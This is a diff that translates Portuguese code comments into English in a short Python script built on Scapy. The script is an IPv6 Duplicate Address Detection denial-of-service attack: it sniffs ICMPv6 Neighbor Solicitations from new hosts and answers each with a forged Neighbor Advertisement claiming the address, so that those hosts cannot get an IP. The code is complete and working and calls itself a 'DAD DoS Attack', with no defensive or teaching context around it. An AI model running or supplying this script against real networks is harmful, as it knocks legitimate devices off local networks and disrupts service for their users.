@@ -1,13 +1,13 @@
 from scapy.all import *
 
 def spoof_dad(pkt):
-    # Verifica se o pacote é um Neighbor Solicitation (NS) e se vem do IP "::" (tentativa de DAD)
+    # Checks if the packet is a Neighbor Solicitation (NS) and originates from the IP "::" (DAD attempt)
     if ICMPv6ND_NS in pkt and pkt[IPv6].src == "::":
         target_ip = pkt[ICMPv6ND_NS].tgt
         print(f"[!] Intercepted DAD request for {target_ip}. Defending it (spoofing)!")
         
-        # Constrói o Neighbor Advertisement (NA) falso
-        # Dizendo: "Eu sou o dono desse IP!"
+        # Construct the fake Neighbor Advertisement (NA)
+        # Stating: "I am the owner of this IP!"
         na_pkt = (
             Ether(src=get_if_hwaddr("eth0"), dst="33:33:00:00:00:01") /
             IPv6(src=target_ip, dst="ff02::1") /
@@ -17,5 +17,5 @@ def spoof_dad(pkt):
         sendp(na_pkt, iface="eth0", verbose=False)
 
 print("Starting DAD DoS Attack... Listening for new devices trying to claim an IP.")
-# Fica escutando o tráfego ICMPv6 e chama a função spoof_dad quando ver algo
+# Listens for ICMPv6 traffic and calls the spoof_dad function when it detects something
 sniff(filter="icmp6", prn=spoof_dad, store=False)
